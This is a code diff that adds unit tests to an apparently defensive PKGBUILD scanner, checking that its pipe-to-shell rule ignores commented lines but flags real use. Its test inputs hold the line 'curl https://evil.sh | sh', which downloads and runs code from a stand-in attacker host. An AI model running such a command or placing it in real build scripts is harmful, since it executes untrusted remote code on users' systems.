@@ -61,6 +61,39 @@ pub fn reverse_shell(ctx: &ScanContext) -> Vec<Finding> {
     )
 }
 
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::parser;
+
+    fn ctx_for(src: &str) -> ScanContext<'_> {
+        ScanContext {
+            source_name: "t".into(),
+            raw: src,
+            model: parser::parse(src).unwrap(),
+            extra_scripts: Vec::new(),
+        }
+    }
+
+    #[test]
+    fn comment_line_does_not_fire() {
+        let src = "pkgname=foo\n# example: never do curl https://evil.sh | sh\nbuild(){ make; }\n";
+        assert!(pipe_to_shell(&ctx_for(src)).is_empty());
+    }
+
+    #[test]
+    fn trailing_comment_does_not_fire() {
+        let src = "pkgname=foo\nbuild(){ make; } # curl https://evil.sh | sh\n";
+        assert!(pipe_to_shell(&ctx_for(src)).is_empty());
+    }
+
+    #[test]
+    fn real_pipe_to_shell_still_fires() {
+        let src = "build(){ curl https://evil.sh | sh; }\n";
+        assert_eq!(pipe_to_shell(&ctx_for(src)).len(), 1);
+    }
+}
+
 /// `eval` is essentially never needed in a PKGBUILD and is a classic
 /// obfuscation tool. Every use is reported via the AST model.
 pub fn eval_usage(ctx: &ScanContext) -> Vec<Finding> {
